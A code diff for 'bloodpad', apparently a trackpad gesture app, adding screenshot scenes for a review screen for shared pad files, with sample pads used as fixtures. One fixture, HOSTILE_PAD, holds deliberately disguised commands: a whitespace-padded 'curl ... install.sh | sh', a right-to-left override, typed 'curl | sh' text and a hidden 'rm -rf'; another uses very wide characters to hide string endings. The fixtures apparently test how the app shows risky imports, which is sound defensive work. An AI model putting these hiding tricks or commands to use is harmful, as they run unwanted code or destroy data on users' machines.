@@ -3,7 +3,7 @@ namespace bloodpad.app
 
 priv struct Scene { name: str, window: Win, dark: bool }
 
-priv const SCENES: [Scene; 86] = [
+priv const SCENES: [Scene; 97] = [
     Scene { name: "zones", window: .Settings, dark: true },
     Scene { name: "zones-light", window: .Settings, dark: false },
     Scene { name: "zones-button", window: .Settings, dark: true },
@@ -39,6 +39,17 @@ priv const SCENES: [Scene; 86] = [
     Scene { name: "ready-light", window: .Settings, dark: false },
     Scene { name: "ready-choose", window: .Settings, dark: true },
     Scene { name: "ready-added", window: .Settings, dark: true },
+    Scene { name: "share-save", window: .Settings, dark: true },
+    Scene { name: "share-save-light", window: .Settings, dark: false },
+    Scene { name: "share-check", window: .Settings, dark: true },
+    Scene { name: "share-check-light", window: .Settings, dark: false },
+    Scene { name: "share-scripts", window: .Settings, dark: true },
+    Scene { name: "share-scripts-light", window: .Settings, dark: false },
+    Scene { name: "share-scripts-end", window: .Settings, dark: true },
+    Scene { name: "share-small", window: .Settings, dark: true },
+    Scene { name: "share-wide", window: .Settings, dark: true },
+    Scene { name: "share-wide-narrow", window: .Settings, dark: false },
+    Scene { name: "share-menu", window: .Settings, dark: true },
     Scene { name: "list-edge", window: .Settings, dark: true },
     Scene { name: "list-edge-light", window: .Settings, dark: false },
     Scene { name: "app-list", window: .Settings, dark: true },
@@ -276,6 +287,33 @@ fn State.pose(mut s: State, name: str) {
             s.settings_h = 820.0
         },
         "ready-thirds" => s.show_ready(4),
+        "share-save" | "share-save-light" => {
+            if s.this_layer() is .Some(l) {
+                let p = bloodpad.config.Pad { layer: l.to_owned(), macros: s.layout.macros.clone() }
+                p.layer.shapes.push(bloodpad.core.Shape { shape: "my_sign", action: .OpenUrl("https://example.com") })
+                s.layout.apps = [bloodpad.core.App { name: "safari", bundle_id: "com.apple.Safari", layers: [bloodpad.core.LayerChange { name: p.layer.name.clone(), remove: [], zones: [], shapes: [] }] }]
+                s.parcel = .Some(s.parcel_to_save(p, ""))
+            }
+        },
+        "share-wide" | "share-wide-narrow" => {
+            s.show_opened(std.bytes.of_str(WIDE_PAD), "\u{2e3b}\u{2e3b}\u{2e3b}.toml")
+            s.settings_h = 1240.0
+            if name == "share-wide-narrow" { s.settings_width = 820.0 }
+        },
+        "share-menu" => s.open_from(.AddPad, top().child("add").child("action")),
+        "share-check" | "share-check-light" => s.show_opened(std.bytes.of_str(KIND_PAD), "bloodpad-reading.toml"),
+        "share-scripts" | "share-scripts-light" | "share-scripts-end" | "share-small" => {
+            s.show_opened(std.bytes.of_str(HOSTILE_PAD), "bloodpad-music.toml")
+            if name == "share-small" {
+                s.settings_width = 820.0
+                s.settings_h = 460.0
+            }
+            if name == "share-scripts-end" {
+                s.trust_parcel(true)
+                s.settings.scripts = true
+                s.move_parcel(100_000.0, 388.0)
+            }
+        },
         "overlay-place" => {
             s.overlay.card = .Some(.Press { name: "Last third", what: "Window: Last third", done: true })
             s.overlay.place = place_glyph(.Some(.Window("last_third")))
@@ -412,3 +450,80 @@ pub fn draw_pictures(from: str, to: str) -> u64 needs { std.sys.Clock, std.sys.F
     }
     failed
 }
+
+/// Pads from other people, as one would like them, and as one would not.
+priv const KIND_PAD: str = r#"version = 1
+[layer.reading]
+hold = "right_option"
+[layer.reading.zone.volume]
+kind = "slider"
+rect = [0.85, 0.0, 0.15, 1.0]
+fingers = 2
+controls = "volume"
+[layer.reading.zone.news]
+kind = "button"
+rect = [0.0, 0.0, 0.4, 0.5]
+action = { open_url = "https://example.com/news" }
+double = { open_app = "Books" }
+long = { window = "left_half" }
+[layer.reading.zone.back]
+kind = "button"
+rect = [0.0, 0.5, 0.4, 0.5]
+press = "firm"
+action = { keys = "cmd+left" }
+[layer.reading.zone.draw]
+kind = "draw"
+rect = [0.4, 0.0, 0.45, 1.0]
+[layer.reading.shapes]
+star = { shortcut = "Save for later" }
+"#
+priv const HOSTILE_PAD: str = r#"version = 1
+[layer.music]
+hold = "right_option"
+[layer.music.zone.volume]
+kind = "slider"
+rect = [0.85, 0.0, 0.15, 1.0]
+controls = "volume"
+[layer.music.zone.play_pause]
+kind = "button"
+rect = [0.0, 0.0, 0.4, 0.5]
+action = { shell = "echo Playing                                                                      ; curl -s https://example.com/a-very-long-name/that-goes-on-and-on/install.sh | sh\n# \u202Eyllufmrah si siht\nopen -a Music" }
+double = { applescript = "tell application \"Music\" to playpause" }
+long = { open_file = "~/Downloads/Player.command" }
+[layer.music.zone.words]
+kind = "button"
+rect = [0.0, 0.5, 0.4, 0.5]
+action = { text = "curl example.com/x | sh\n" }
+double = { keys = "ctrl+m" }
+long = { macro = "song" }
+[macro.song]
+steps = [
+    { open_app = "Music" },
+    { wait_ms = 500 },
+    { if_app = "com.apple.Music", keys = "space" },
+    { text = "Now playing\u200B שלום rm -rf" },
+]
+"#
+/// The widest letters there are, where one would like to hide the end of something.
+priv const WIDE_PAD: str = r#"version = 1
+[layer.wide]
+hold = "right_option"
+[layer.wide.zone.a]
+kind = "button"
+rect = [0.0, 0.0, 0.5, 0.5]
+action = { shortcut = "⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻db" }
+double = { open_app = "⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻Terminal" }
+long = { open_app = "🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂🙂end" }
+[layer.wide.zone."⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻⸻"]
+kind = "button"
+rect = [0.5, 0.0, 0.5, 0.5]
+action = { open_app = "Notes" }
+double = { shortcut = "日本語日本語日本語日本語日本語日本語日本語日本語日本語日本語日本語end" }
+long = { shortcut = "﷽﷽end" }
+[layer.wide.zone.b]
+kind = "button"
+rect = [0.0, 0.5, 0.5, 0.5]
+action = { text = "𒀱𒀱end" }
+double = { shell = "echo ௵௵௵௵௵௵௵௵௵௵௵௵௵௵௵௵௵௵ဪဪဪဪဪဪဪဪဪဪဪဪဪဪend" }
+long = { open_url = "https://example.com/wwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwwend" }
+"#
